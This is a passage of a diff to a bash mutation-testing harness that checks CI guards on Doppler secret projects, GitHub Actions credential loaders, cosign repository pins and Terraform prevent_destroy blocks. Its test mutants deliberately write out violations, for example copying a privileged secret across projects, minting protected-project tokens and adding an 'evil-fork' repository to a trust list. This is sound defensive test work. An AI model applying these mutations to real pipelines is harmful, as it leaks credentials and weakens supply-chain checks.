+if mutate g8b-mistyped-loader-input "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 1 '/^          doppler-token-tf: true$/a\          inngest-flipread-token: true'; then
+  fixcensus "$MUTDIR" "$T/mut/g8b-typo.tsv" ""
+  mutant_red g8b-mistyped-loader-input wf_row "$T/mut/g8b-typo.tsv" "G8b:"
+  g8_cause g8b-mistyped-loader-input "$T/mut/g8b-typo.tsv" "G8b:" "undeclared loader input 'inngest-flipread-token'"
+fi
+MUTDIR="$(fixcopy g8b-noinputs)"; assert_fixture_dir "$MUTDIR"
+if mutate g8b-declared-inputs-read-empty "$MUTDIR/tree/.github/actions/infra-credentials/action.yml" 2 's/^inputs:$/inputz:/'; then
+  fixcensus "$MUTDIR" "$T/mut/g8b-noinputs.tsv" ""
+  mutant_red g8b-declared-inputs-read-empty wf_row "$T/mut/g8b-noinputs.tsv" "G8b:"
+  g8_cause g8b-declared-inputs-read-empty "$T/mut/g8b-noinputs.tsv" "G8b:" "the loader declares no inputs"
+fi
+MUTDIR="$(fixcopy g8k-collide)"; assert_fixture_dir "$MUTDIR"
+if mutate g8k-case-variant-collision "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 2 '/^          doppler-token-tf: true$/a\          inngest-flip-read-token: false\n          INNGEST-FLIP-READ-TOKEN: true'; then
+  fixcensus "$MUTDIR" "$T/mut/g8k-collide.tsv" ""
+  mutant_red g8k-case-variant-collision wf_row "$T/mut/g8k-collide.tsv" "G8k:"
+fi
+MUTDIR="$(fixcopy g8b-case-nl)"; assert_fixture_dir "$MUTDIR"
+if mutate g8b-mixed-case-input-to-non-loader "$MUTDIR/tree/.github/workflows/marketplace-verify.yml" 1 '/^          installation-id: "166065653"$/a\          Inngest-Flip-Read-Token: true'; then
+  fixcensus "$MUTDIR" "$T/mut/g8b-case-nl.tsv" ""
+  mutant_red g8b-mixed-case-input-to-non-loader wf_row "$T/mut/g8b-case-nl.tsv" "G8b:"
+fi
+for _ci in "g6q-mixed-case-opt-in|GitHub-App-Runtime-Token|G6q" "g8a-mixed-case-opt-in|R2-Account-Tokens|G8a" \
+           "g8c-mixed-case-opt-in|Doppler-Token-TF|G8c"; do
+  IFS='|' read -r _ci_name _ci_key _ci_row <<< "$_ci"
+  MUTDIR="$(fixcopy "$_ci_name")"; assert_fixture_dir "$MUTDIR"
+  if mutate "$_ci_name" "$MUTDIR/tree/.github/workflows/tierb-reusable-called.yml" 1 "/^          doppler-token-infra-privileged:/a\\          $_ci_key: true"; then
+    fixcensus "$MUTDIR" "$T/mut/$_ci_name.tsv" ""
+    mutant_red "$_ci_name" wf_row "$T/mut/$_ci_name.tsv" "$_ci_row:"
+  fi
+done
+MUTDIR="$(fixcopy g1-2b-case)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-2b-mixed-case-legacy-fallback "$MUTDIR/tree/.github/workflows/tierb-conditional.yml" 1 '/doppler-token-infra-privileged:/a\          Doppler-Token-Legacy: ${{ secrets.DOPPLER_TOKEN }}'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-2b-case.tsv" ""
+  mutant_red g1-2b-mixed-case-legacy-fallback wf_row "$T/mut/g1-2b-case.tsv" "G1j:"
+fi
+# The one-member checker (the live map's shape): its fixture map names exactly zz-ifr.yml::host_replace (one landing, shared by rows 3, 4b
+# and 4c). g8k_ifr_wf <dir> <extra-step-yaml> writes that job, opted in with the quoted spelling "true".
+cp "$T/ipt.py" "$T/ipt-g8k-pr2.py" || { printf 'FAIL SETUP: g8k-pr2 checker copy\n' >&2; exit 1; }
+g8k_ifr_wf() {
+  printf 'name: zz ifr\non: workflow_dispatch\njobs:\n  host_replace:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: ./.github/actions/infra-credentials\n        with:\n          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n          inngest-flip-read-token: "true"\n%b' "$2" > "$1/tree/.github/workflows/zz-ifr.yml"
+}
+if mutate g8k-pr2-shaped-map "$T/ipt-g8k-pr2.py" 2 's/^IFR_OPTIN_EXPECTED = \{"workflows\/apply-web-platform-infra\.yml::inngest_host_replace": "true"\} if CHECK_GIT else \{\}$/IFR_OPTIN_EXPECTED = {"workflows\/zz-ifr.yml::host_replace": "true"}/'; then
+  MUTDIR="$(fixcopy g8k-pr2-pass)"; assert_fixture_dir "$MUTDIR"
+  g8k_ifr_wf "$MUTDIR" ""
+  if fixture_written g8k-pr2-one-member-must-pass "$MUTDIR/tree/.github/workflows/zz-ifr.yml"; then
+    python3 "$T/ipt-g8k-pr2.py" "$MUTDIR/tree/.github" "$MUTDIR/tree" "" "$MUTDIR/base" > "$T/mut/g8k-pr2-pass.tsv" 2> "$T/mut/g8k-pr2-pass.tsv.err"
+    _g8k_bad="$(awk -F'\t' '$1 != "ok" { print $2 }' "$T/mut/g8k-pr2-pass.tsv")"
+    if grep -q $'^ok\tG8k:' "$T/mut/g8k-pr2-pass.tsv" && grep -q $'^ok\tG8b:' "$T/mut/g8k-pr2-pass.tsv" && [ -z "$_g8k_bad" ]; then
+      pass "G8k must-PASS (one-member map): the one mapped job opted in with \"true\" is GREEN on G8k, G8b and every other row"
+    else
+      fail "G8k must-PASS (one-member map): the mapped opt-in went RED" "bad=$(printf '%s' "$_g8k_bad" | tr '\n' ' ' | cut -c1-200) $(grep -E $'\tG8[kb]:' "$T/mut/g8k-pr2-pass.tsv" | cut -c1-200)"
+    fi
+  fi
+  MUTDIR="$(fixcopy g8k-second)"; assert_fixture_dir "$MUTDIR"
+  g8k_ifr_wf "$MUTDIR" ""
+  if fixture_written g8k-second-member-fixture "$MUTDIR/tree/.github/workflows/zz-ifr.yml" \
+     && mutate g8k-second-member "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 1 '/^          doppler-token-tf: true$/a\          inngest-flip-read-token: true'; then
+    python3 "$T/ipt-g8k-pr2.py" "$MUTDIR/tree/.github" "$MUTDIR/tree" "" "$MUTDIR/base" > "$T/mut/g8k-second.tsv" 2> "$T/mut/g8k-second.tsv.err"
+    mutant_red g8k-second-member wf_row "$T/mut/g8k-second.tsv" "G8k:"
+  fi
+  MUTDIR="$(fixcopy g8b-ifr-second)"; assert_fixture_dir "$MUTDIR"
+  g8k_ifr_wf "$MUTDIR" '      - uses: ./.github/actions/infra-credentials\n'
+  if fixture_written g8b-ifr-only-job-second-loader-step "$MUTDIR/tree/.github/workflows/zz-ifr.yml"; then
+    python3 "$T/ipt-g8k-pr2.py" "$MUTDIR/tree/.github" "$MUTDIR/tree" "" "$MUTDIR/base" > "$T/mut/g8b-ifr-second.tsv" 2> "$T/mut/g8b-ifr-second.tsv.err"
+    mutant_red g8b-ifr-only-job-second-loader-step wf_row "$T/mut/g8b-ifr-second.tsv" "G8b:"
+  fi
+fi
 # Row s — the caller-ref pin dropped; the tag arm restored; the repository value resolved and wrong.
 MUTDIR="$(fixcopy g6s-ref)"; assert_fixture_dir "$MUTDIR"
 if mutate g6s-workflow-ref-flag-dropped "$MUTDIR/tree/apps/web-platform/infra/ci-deploy.sh" 1 '/--certificate-github-workflow-ref=/d'; then
@@ -4380,9 +8277,14 @@ if mutate g6s-identity-tag-arm "$MUTDIR/tree/apps/web-platform/infra/ci-deploy.s
   mutant_red g6s-identity-tag-arm wf_row "$T/mut/g6s-tag.tsv" "G6s:"
 fi
 MUTDIR="$(fixcopy g6s-repo)"; assert_fixture_dir "$MUTDIR"
-if mutate g6s-repository-value "$MUTDIR/tree/apps/web-platform/infra/ci-deploy.sh" 2 's/^readonly COSIGN_WORKFLOW_REPOSITORY="jikig-ai\/soleur"$/readonly COSIGN_WORKFLOW_REPOSITORY="jikig-ai\/soleur-fork"/'; then
+if mutate g6s-repository-value "$MUTDIR/tree/apps/web-platform/infra/ci-deploy.sh" 2 's/^readonly -a COSIGN_WORKFLOW_REPOSITORIES=\("jikig-ai\/soleur" "soleur-ai\/soleur"\)$/readonly -a COSIGN_WORKFLOW_REPOSITORIES=("jikig-ai\/soleur-fork" "soleur-ai\/soleur")/'; then
   fixcensus "$MUTDIR" "$T/mut/g6s-repo.tsv" ""
   mutant_red g6s-repository-value wf_row "$T/mut/g6s-repo.tsv" "G6s:"
+fi
+MUTDIR="$(fixcopy g6s-repo3)"; assert_fixture_dir "$MUTDIR"
+if mutate g6s-repository-third-entry "$MUTDIR/tree/apps/web-platform/infra/ci-deploy.sh" 2 's/^readonly -a COSIGN_WORKFLOW_REPOSITORIES=\("jikig-ai\/soleur" "soleur-ai\/soleur"\)$/readonly -a COSIGN_WORKFLOW_REPOSITORIES=("jikig-ai\/soleur" "soleur-ai\/soleur" "evil-fork\/soleur")/'; then
+  fixcensus "$MUTDIR" "$T/mut/g6s-repo3.tsv" ""
+  mutant_red g6s-repository-third-entry wf_row "$T/mut/g6s-repo3.tsv" "G6s:"
 fi
 # Row u — a credential-file loader without the unset.
 MUTDIR="$(fixcopy g6u)"; assert_fixture_dir "$MUTDIR"
@@ -4497,6 +8399,11 @@ if mutate g7e-cross-project-reference "$MUTDIR/tree/.github/workflows/tiera.yml"
   fixcensus "$MUTDIR" "$T/mut/g7e-xref.tsv" ""
   mutant_red g7e-cross-project-reference wf_row "$T/mut/g7e-xref.tsv" "G7e:"
 fi
+MUTDIR="$(fixcopy g7e-xref-broad)"; assert_fixture_dir "$MUTDIR"
+if mutate g7e-cross-project-reference-broad "$MUTDIR/tree/.github/workflows/tiera.yml" 1 '$a\          echo '"'"'K=${soleur-infra-privileged.prd.DOPPLER_TOKEN_INNGEST_FLIP_READ}'"'"' | doppler secrets upload -p soleur -c prd_terraform > /dev/null'; then
+  fixcensus "$MUTDIR" "$T/mut/g7e-xref-broad.tsv" ""
+  mutant_red g7e-cross-project-reference-broad wf_row "$T/mut/g7e-xref-broad.tsv" "G7e:"
+fi
 # Row d, second tranche -- a mint with the project QUOTED, one inside a composite action, and the three stores a one-line
 # `gh secret set --env` grep did not see (a trailing comment carrying `--env`, the library's repository-level helper, a REST PUT).
 MUTDIR="$(fixcopy g7d-quoted)"; assert_fixture_dir "$MUTDIR"
@@ -4543,7 +8450,8 @@ fi
 # `-e` short flag and a continuation line, plus an unrelated stateful resource whose text and comments mention the project.
 MUTDIR="$(fixcopy g7-must-pass)"; assert_fixture_dir "$MUTDIR"
 g7_script "$MUTDIR" archive/20260101-feat-g7 'printf %s "$T" | gh secret set DOPPLER_TOKEN_INFRA_APP \
-  -e infra-privileged -R jikig-ai/soleur'
+  -e infra-privileged -R jikig-ai/soleur
+printf %s "$T" | gh secret set DOPPLER_TOKEN_DEPLOY_CHANNEL --env inngest-cutover -R jikig-ai/soleur'
 printf '# soleur-infra-app is documented here\n/* resource "doppler_secret" "x" { project = "soleur-infra-app" } */\nresource "doppler_secret" "ok" {\n  project = "soleur"  // not soleur-infra-app\n  config  = "prd"\n  name    = "K"\n  value   = "mentions soleur-infra-app only in a value"\n}\n' > "$MUTDIR/tree/apps/web-platform/infra/zz-g7-ok.tf"
 fixcensus "$MUTDIR" "$T/mut/g7-pass.tsv" ""
 if awk -F'\t' 'index($2, "G7c:") == 1 && $1 == "ok" { c = 1 } index($2, "G7d:") == 1 && $1 == "ok" && index($2, "[1 bootstrap script(s)]") { d = 1 } END { exit (c && d) ? 0 : 1 }' "$T/mut/g7-pass.tsv"; then
@@ -4736,7 +8644,7 @@ if mutate g7f-h4-lowercase-narrow-token "$MUTDIR/tree/.github/workflows/release.
   fi
 fi
 # G7 row PRESENCE (a count floor cannot tell a renamed or dropped row from a duplicated one), as G6h2 does for Guard 6.
-G7_ROW_IDS="G7c G7d G7e G7f"
+G7_ROW_IDS="G7c G7c2 G7d G7e G7f G7i G7k"
 g7_present() { rows_present "$1" "$G7_ROW_IDS"; }
 if g7_present "$T/live.tsv" && g7_present "$T/control.tsv"; then
   pass "G7h2: every named G7 row id ($G7_ROW_IDS) is present in the live and the control census"
@@ -4760,9 +8668,636 @@ else
   fail "M-g7h2-g7f-row-missing: the removal did not land on exactly one line"
 fi
 
+# ── #13623-A G7k mutants: every G7 project's doppler_project and doppler_environment carry prevent_destroy ──
+# Each mutant is pinned to its CAUSE (the member or the missing type named in G7k's detail), so a G7k that reds
+# for some other reason cannot pass a row. Rows 1-6 are Guard 4's mutation matrix in the plan.
+# shellcheck disable=SC2317,SC2329  # invoked indirectly through mutant_red
+g7k_red_because() { # <tsv> <detail substring> — 1 only when G7k is present, not ok, and its detail names the cause
+  [ -s "$1" ] || { printf 'UNRESOLVED: census TSV %s is missing or empty\n' "$1" >&2; return 2; }
+  awk -F'\t' -v w="$2" 'index($2, "G7k:") == 1 && $1 != "ok" && index($3, w) > 0 { f = 1 } END { exit f ? 1 : 0 }' "$1"
+}
+G7K_R2="apps/web-platform/infra/r2-account-tokens-project.tf"
+G7K_DC="apps/web-platform/infra/deploy-channel-environment.tf"
+G7K_R2_ENV='/^resource "doppler_environment" "r2_account_tokens_prd"/,/^}/'
+# 1 -- the new environment loses prevent_destroy.
+MUTDIR="$(fixcopy g7k-1)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-r2-env-prevent-destroy-dropped "$MUTDIR/tree/$G7K_R2" 1 "${G7K_R2_ENV}{/^    prevent_destroy = true\$/d}"; then
+  fixcensus "$MUTDIR" "$T/mut/g7k-1.tsv" ""
+  mutant_red g7k-r2-env-prevent-destroy-dropped g7k_red_because "$T/mut/g7k-1.tsv" "doppler_environment.r2_account_tokens_prd (soleur-r2-account-tokens) has no lifecycle"
+fi
+# 2 -- an EXISTING member (deploy-channel's environment) loses it: the row covers every G7 project, not only the new one.
+MUTDIR="$(fixcopy g7k-2)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-dc-env-prevent-destroy-dropped "$MUTDIR/tree/$G7K_DC" 1 '/^resource "doppler_environment" "deploy_channel_prd"/,/^}/{/^    prevent_destroy = true$/d}'; then
+  fixcensus "$MUTDIR" "$T/mut/g7k-2.tsv" ""
+  mutant_red g7k-dc-env-prevent-destroy-dropped g7k_red_because "$T/mut/g7k-2.tsv" "doppler_environment.deploy_channel_prd (soleur-deploy-channel) has no lifecycle"
+fi
+# 3 -- `prevent_destroy = false` on the new project.
+MUTDIR="$(fixcopy g7k-3)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-r2-project-prevent-destroy-false "$MUTDIR/tree/$G7K_R2" 2 '/^resource "doppler_project" "r2_account_tokens"/,/^}/s/^(    prevent_destroy = )true$/\1false/'; then
+  fixcensus "$MUTDIR" "$T/mut/g7k-3.tsv" ""
+  mutant_red g7k-r2-project-prevent-destroy-false g7k_red_because "$T/mut/g7k-3.tsv" "doppler_project.r2_account_tokens (soleur-r2-account-tokens) has no lifecycle"
+fi
+# 4 -- the real line removed and a commented copy added in its place. The landing is asserted INSIDE the targeted
+# lifecycle block (one commented line there, no live one), and the project block's live line is left alone, so the
+# verdict cannot come from a mutation that merely changed the file somewhere else.
+MUTDIR="$(fixcopy g7k-4)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-r2-env-prevent-destroy-only-in-comment "$MUTDIR/tree/$G7K_R2" 2 "${G7K_R2_ENV}s/^(    )prevent_destroy = true\$/\\1# prevent_destroy = true/"; then
+  if awk '/^resource "doppler_environment" "r2_account_tokens_prd"/ { r = 1 } r && /^  lifecycle \{$/ { l = 1 }
+          r && l && /^    # prevent_destroy = true$/ { c++ } r && l && /^    prevent_destroy = true$/ { u++ }
+          r && l && /^  \}$/ { l = 0 } r && /^\}$/ { r = 0 } END { exit (c == 1 && u == 0) ? 0 : 1 }' "$MUTDIR/tree/$G7K_R2" \
+     && [ "$(grep -c '^    prevent_destroy = true$' "$MUTDIR/tree/$G7K_R2")" -eq 1 ]; then
+    pass "M-g7k-r2-env-prevent-destroy-only-in-comment: both edits landed inside the environment's lifecycle block; the project's live line is intact"
+    fixcensus "$MUTDIR" "$T/mut/g7k-4.tsv" ""
+    mutant_red g7k-r2-env-prevent-destroy-only-in-comment g7k_red_because "$T/mut/g7k-4.tsv" "doppler_environment.r2_account_tokens_prd (soleur-r2-account-tokens) has no lifecycle"
+  else
+    fail "M-g7k-r2-env-prevent-destroy-only-in-comment: the edits did not land inside the targeted lifecycle block"
+  fi
+fi
+# 5 -- the resolver's own dispatch: the project literal no longer matches, so it resolves 0 members. Per-project
+# presence (row 6's clause) is what reds it; a quantifier over the resolved members alone would be vacuously green.
+MUTDIR="$(fixcopy g7k-5)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-r2-resolves-no-member "$MUTDIR/tree/$G7K_R2" 2 's/"soleur-r2-account-tokens"/"soleur-r2-account-tokens-x"/'; then
+  fixcensus "$MUTDIR" "$T/mut/g7k-5.tsv" ""
+  mutant_red g7k-r2-resolves-no-member g7k_red_because "$T/mut/g7k-5.tsv" "soleur-r2-account-tokens resolves no doppler_project"
+fi
+# 6 -- the new environment deleted and a second (protected) environment added to deploy-channel, so the TOTAL member
+# count stays 6. Per-project presence reds it; a total count would not.
+MUTDIR="$(fixcopy g7k-6)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-r2-env-deleted "$MUTDIR/tree/$G7K_R2" 8 "${G7K_R2_ENV}d"; then
+  printf 'resource "doppler_environment" "deploy_channel_stg" {\n  project = doppler_project.deploy_channel.name\n  slug    = "stg"\n  name    = "Staging"\n  lifecycle {\n    prevent_destroy = true\n  }\n}\n' >> "$MUTDIR/tree/$G7K_DC"
+  _g7k6="$(cat "$MUTDIR/tree/apps/web-platform/infra/infra-app-project.tf" "$MUTDIR/tree/$G7K_DC" "$MUTDIR/tree/$G7K_R2" | grep -cE '^resource "doppler_(project|environment)" ')"
+  if [ "$(grep -c '^resource "doppler_environment" ' "$MUTDIR/tree/$G7K_DC")" -eq 2 ] && [ "$_g7k6" -eq 6 ]; then
+    MUTANTS_RUN=$((MUTANTS_RUN + 1)); pass "M-g7k-dc-second-env-added: deploy-channel carries two environments and the carriers' member total stays 6"
+    fixcensus "$MUTDIR" "$T/mut/g7k-6.tsv" ""
+    mutant_red g7k-r2-env-deleted-count-unchanged g7k_red_because "$T/mut/g7k-6.tsv" "soleur-r2-account-tokens resolves no doppler_environment"
+  else
+    fail "M-g7k-dc-second-env-added: the second environment did not land (envs in deploy-channel / member total = $_g7k6)"
+  fi
+fi
+# (#13627 review) 7-10: what the row could not see before its bodies were scrubbed and its member set widened.
+# 7 -- a `{` inside the project's description, with the project's prevent_destroy removed. Unscrubbed, the stray
+# brace carried the project's body into the environment block and borrowed ITS lifecycle.
+MUTDIR="$(fixcopy g7k-7)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-r2-project-brace-in-string "$MUTDIR/tree/$G7K_R2" 3 '/^resource "doppler_project" "r2_account_tokens"/,/^}/{s/^(  description = ")/\1see {issue /;/^    prevent_destroy = true$/d}'; then
+  fixcensus "$MUTDIR" "$T/mut/g7k-7.tsv" ""
+  mutant_red g7k-r2-project-brace-in-string g7k_red_because "$T/mut/g7k-7.tsv" "doppler_project.r2_account_tokens (soleur-r2-account-tokens) has no lifecycle"
+fi
+# 8 -- the environment's real prevent_destroy removed and the same text carried by a heredoc attribute.
+MUTDIR="$(fixcopy g7k-8)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-r2-env-prevent-destroy-in-heredoc "$MUTDIR/tree/$G7K_R2" 5 "${G7K_R2_ENV}{s/^  name    = \"Production\"\$/  name    = <<EOT\\n  lifecycle {\\n    prevent_destroy = true\\n  }\\nEOT/;/^    prevent_destroy = true\$/d}"; then
+  fixcensus "$MUTDIR" "$T/mut/g7k-8.tsv" ""
+  mutant_red g7k-r2-env-prevent-destroy-in-heredoc g7k_red_because "$T/mut/g7k-8.tsv" "doppler_environment.r2_account_tokens_prd (soleur-r2-account-tokens) has no lifecycle"
+fi
+# 9 -- a second environment whose project is a local: it cannot be resolved to a project, so it is refused.
+MUTDIR="$(fixcopy g7k-9)"; assert_fixture_dir "$MUTDIR"
+printf 'locals {\n  r2 = "soleur-r2-account-tokens"\n}\n\nresource "doppler_environment" "r2_account_tokens_stg" {\n  project = local.r2\n  slug    = "stg"\n  name    = "Staging"\n}\n' >> "$MUTDIR/tree/$G7K_R2"
+if grep -q '^  project = local.r2$' "$MUTDIR/tree/$G7K_R2"; then
+  MUTANTS_RUN=$((MUTANTS_RUN + 1)); pass "M-g7k-env-project-via-local: an environment naming its project through a local added"
+  fixcensus "$MUTDIR" "$T/mut/g7k-9.tsv" ""
+  mutant_red g7k-env-project-via-local g7k_red_because "$T/mut/g7k-9.tsv" "doppler_environment.r2_account_tokens_stg project is not a literal"
+else
+  fail "M-g7k-env-project-via-local: the environment did not land"
+fi
+# 10 -- an unprotected doppler_config on the new project (a branch config holds owner-entered values too).
+MUTDIR="$(fixcopy g7k-10)"; assert_fixture_dir "$MUTDIR"
+printf 'resource "doppler_config" "r2_account_tokens_prd_branch" {\n  project     = doppler_project.r2_account_tokens.name\n  environment = doppler_environment.r2_account_tokens_prd.slug\n  name        = "prd_branch"\n}\n' >> "$MUTDIR/tree/$G7K_R2"
+if grep -q '^resource "doppler_config" "r2_account_tokens_prd_branch"' "$MUTDIR/tree/$G7K_R2"; then
+  MUTANTS_RUN=$((MUTANTS_RUN + 1)); pass "M-g7k-config-unprotected: an unprotected doppler_config on the r2 project added"
+  fixcensus "$MUTDIR" "$T/mut/g7k-10.tsv" ""
+  mutant_red g7k-config-unprotected g7k_red_because "$T/mut/g7k-10.tsv" "doppler_config.r2_account_tokens_prd_branch (soleur-r2-account-tokens) has no lifecycle"
+else
+  fail "M-g7k-config-unprotected: the config did not land"
+fi
+# 11 -- a `{` the scrub cannot blank (a quote nested in an interpolation) and the project's prevent_destroy removed.
+MUTDIR="$(fixcopy g7k-11)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-r2-project-brace-in-interpolation "$MUTDIR/tree/$G7K_R2" 3 '/^resource "doppler_project" "r2_account_tokens"/,/^}/{s/^(  description = ")/\1${"{"} /;/^    prevent_destroy = true$/d}'; then
+  fixcensus "$MUTDIR" "$T/mut/g7k-11.tsv" ""
+  mutant_red g7k-r2-project-brace-in-interpolation g7k_red_because "$T/mut/g7k-11.tsv" "doppler_project.r2_account_tokens (soleur-r2-account-tokens) body runs into the next top-level block"
+fi
+# 12 (#13719) -- the runtime App project's retired-key config loses prevent_destroy.
+MUTDIR="$(fixcopy g7k-12)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-runtime-config-unprotected "$MUTDIR/tree/apps/web-platform/infra/github-app-runtime-project.tf" 1 '/^resource "doppler_config" "github_app_runtime_prd_retired"/,/^}/{/^    prevent_destroy = true$/d}'; then
+  fixcensus "$MUTDIR" "$T/mut/g7k-12.tsv" ""
+  mutant_red g7k-runtime-config-unprotected g7k_red_because "$T/mut/g7k-12.tsv" "doppler_config.github_app_runtime_prd_retired (soleur-github-app) has no lifecycle { prevent_destroy = true }"
+fi
+# Harness MUST-RED: the fixture carrier of the new project missing, so G7c reads the project as undeclared.
+MUTDIR="$(fixcopy g7k-h1)"; assert_fixture_dir "$MUTDIR"
+rm -f "$MUTDIR/tree/$G7K_R2"
+if [ ! -e "$MUTDIR/tree/$G7K_R2" ] && [ -s "$FIX/tree/$G7K_R2" ]; then
+  MUTANTS_RUN=$((MUTANTS_RUN + 1)); pass "M-g7k-h1-carrier-missing: the r2-account-tokens fixture carrier removed from a pristine copy"
+  fixcensus "$MUTDIR" "$T/mut/g7k-h1.tsv" ""
+  mutant_red g7k-h1-carrier-missing wf_row "$T/mut/g7k-h1.tsv" "G7c:"
+else
+  fail "M-g7k-h1-carrier-missing: the carrier removal did not land"
+fi
+# Harness MUST-PASS: prevent_destroy after a create_before_destroy line in the same lifecycle block, and a
+# github_repository_environment (no prevent_destroy, as in the real deploy-channel-environment.tf) beside the
+# narrow carrier. G7k quantifies over doppler_project/doppler_environment/doppler_config only, so it stays GREEN.
+MUTDIR="$(fixcopy g7k-h2)"; assert_fixture_dir "$MUTDIR"
+if mutate g7k-h2-create-before-destroy-first "$MUTDIR/tree/$G7K_R2" 1 "${G7K_R2_ENV}s/^(    )prevent_destroy = true\$/\\1create_before_destroy = true\\n\\1prevent_destroy = true/"; then
+  printf 'resource "github_repository_environment" "deploy_channel" {\n  repository  = "soleur"\n  environment = "deploy-channel"\n}\n' >> "$MUTDIR/tree/$G7K_DC"
+  # (#13627 fix round) the compliant twins of mutants 9 and 10: a protected environment whose project is a
+  # plain literal, and a protected doppler_config. A checker refusing every literal or every config reds here.
+  printf 'resource "doppler_environment" "r2_literal" {\n  project = "soleur-r2-account-tokens"\n  slug    = "stg"\n  name    = "stg"\n\n  lifecycle {\n    prevent_destroy = true\n  }\n}\n\nresource "doppler_config" "r2_prd_branch" {\n  project     = doppler_project.r2_account_tokens.name\n  environment = doppler_environment.r2_account_tokens_prd.slug\n  name        = "prd_branch"\n\n  lifecycle {\n    prevent_destroy = true\n  }\n}\n' >> "$MUTDIR/tree/$G7K_R2"
+  if grep -q '^resource "github_repository_environment" "deploy_channel"' "$MUTDIR/tree/$G7K_DC" \
+     && grep -q '^resource "doppler_config" "r2_prd_branch"' "$MUTDIR/tree/$G7K_R2"; then
+    MUTANTS_RUN=$((MUTANTS_RUN + 1)); pass "M-g7k-h2-github-environment-beside: an unprotected github_repository_environment added to the deploy-channel carrier"
+    fixcensus "$MUTDIR" "$T/mut/g7k-h2.tsv" ""
+    if awk -F'\t' 'index($2, "G7k:") == 1 && $1 == "ok" { k = 1 } END { exit k ? 0 : 1 }' "$T/mut/g7k-h2.tsv"; then
+      pass "M-g7k-h2-must-pass: G7k stays GREEN on prevent_destroy after create_before_destroy, an unprotected non-Doppler resource, a literal-project environment and a protected doppler_config"
+    else
+      fail "M-g7k-h2-must-pass: G7k reds a compliant input" "$(grep -F 'G7k:' "$T/mut/g7k-h2.tsv" | cut -c1-240)"
+    fi
+  else
+    fail "M-g7k-h2-github-environment-beside: the github_repository_environment did not land"
+  fi
+fi
+
+# ── #9294 deploy-channel mutants: the second G7 project and the G7i narrow arm ────────
+# Each row proves a clause or a project membership binds: a stateful resource on the new
+# project (G7c), a CI mint naming it (G7d), a cross-project reference (G7e), and the
+# three narrow-arm limbs (G7i). Without these, widening the guard's literals could have
+# shipped untested on exactly the project the whole change exists to protect.
+MUTDIR="$(fixcopy g7c-dc)"; assert_fixture_dir "$MUTDIR"
+printf 'resource "doppler_secret" "dc_leak" {\n  project = doppler_project.deploy_channel.name\n  config  = "prd"\n  name    = "X"\n  value   = "x"\n}\n' > "$MUTDIR/tree/apps/web-platform/infra/zz-dc.tf"
+if fixture_written g7c-dc-secret-on-project "$MUTDIR/tree/apps/web-platform/infra/zz-dc.tf"; then
+  fixcensus "$MUTDIR" "$T/mut/g7c-dc.tsv" ""
+  mutant_red g7c-dc-secret-on-project wf_row "$T/mut/g7c-dc.tsv" "G7c:"
+fi
+
+MUTDIR="$(fixcopy g7d-dc)"; assert_fixture_dir "$MUTDIR"
+if mutate g7d-dc-token-mint "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 1 '/^          bash scripts\/tierb-helper\.sh$/a\          doppler configs tokens create g7-dc -p soleur-deploy-channel -c prd --plain > /dev/null'; then
+  fixcensus "$MUTDIR" "$T/mut/g7d-dc.tsv" ""
+  mutant_red g7d-dc-token-mint wf_row "$T/mut/g7d-dc.tsv" "G7d:"
+fi
+
+MUTDIR="$(fixcopy g7e-dc)"; assert_fixture_dir "$MUTDIR"
+if mutate g7e-dc-cross-project-reference "$MUTDIR/tree/.github/workflows/tiera.yml" 1 '$a\          doppler secrets set K='"'"'${soleur-deploy-channel.prd.KEY}'"'"' -p soleur -c prd_terraform --silent >/dev/null'; then
+  fixcensus "$MUTDIR" "$T/mut/g7e-dc.tsv" ""
+  mutant_red g7e-dc-cross-project-reference wf_row "$T/mut/g7e-dc.tsv" "G7e:"
+fi
+
+MUTDIR="$(fixcopy g7i-al)"; assert_fixture_dir "$MUTDIR"
+if mutate g7i-allowlist-drop "$MUTDIR/tree/.github/actions/infra-credentials/action.yml" 2 \
+   's/\|soleur-deploy-channel\)/)/'; then
+  fixcensus "$MUTDIR" "$T/mut/g7i-al.tsv" ""
+  mutant_red g7i-allowlist-drop wf_clause "$T/mut/g7i-al.tsv" "G7i:" allow-list
+fi
+
+MUTDIR="$(fixcopy g7i-tok)"; assert_fixture_dir "$MUTDIR"
+if mutate g7i-empty-token-neutered "$MUTDIR/tree/.github/actions/infra-credentials/action.yml" 2 \
+   's/-z "\$\{DP_DEPLOY_CHANNEL:-\}"/-n "nonempty"/'; then
+  fixcensus "$MUTDIR" "$T/mut/g7i-tok.tsv" ""
+  mutant_red g7i-empty-token-neutered wf_clause "$T/mut/g7i-tok.tsv" "G7i:" empty-token
+fi
+
+MUTDIR="$(fixcopy g7i-prdtf)"; assert_fixture_dir "$MUTDIR"
+if mutate g7i-prd-terraform-read "$MUTDIR/tree/.github/actions/infra-credentials/action.yml" 2 \
+   's/-c prd\)/-c prd_terraform)/'; then
+  fixcensus "$MUTDIR" "$T/mut/g7i-prdtf.tsv" ""
+  mutant_red g7i-prd-terraform-read wf_clause "$T/mut/g7i-prdtf.tsv" "G7i:" no-prd_terraform
+fi
+
+# Review round 1: the new G7i totality limbs. The first appends a SECOND `doppler`
+# invocation inside the arm pointed at a different project+config -- presence-style
+# limbs stay green on it; only argv-totality can fire (no-prd_terraform must not).
+MUTDIR="$(fixcopy g7i-argv)"; assert_fixture_dir "$MUTDIR"
+if mutate g7i-argv-second-read "$MUTDIR/tree/.github/actions/infra-credentials/action.yml" 1 \
+   '/-p soleur-deploy-channel -c prd\)/a\          doppler secrets download --no-file --format json -p soleur -c stg > \/dev\/null'; then
